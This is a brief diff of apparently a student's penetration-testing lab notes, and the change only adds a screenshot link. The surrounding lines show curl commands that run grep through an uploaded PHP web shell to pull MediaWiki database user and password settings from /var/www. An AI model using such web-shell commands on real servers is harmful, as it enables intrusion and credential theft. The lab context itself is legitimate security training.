@@ -62,6 +62,7 @@ Use `grep` to search for keywords like wgDBpassword
 * `curl http://10.0.5.25/upload/Deane_BD.php?cmd=grep+-r+"wgDBuser"+/var/www/`
 ![image](https://github.com/Duncanqwe/SEC-335/assets/70866959/63fcf95b-39cb-47a4-8b03-691736cacc45)
 * `curl http://10.0.5.25/upload/Deane_BD.php?cmd=grep+-r+"wgDBpassword"+/var/www/`
+![image](https://github.com/Duncanqwe/SEC-335/assets/70866959/17b69e15-d4ad-4dda-a15e-b337110ccc7e)
 
 ```
 ## Common Configuration Files
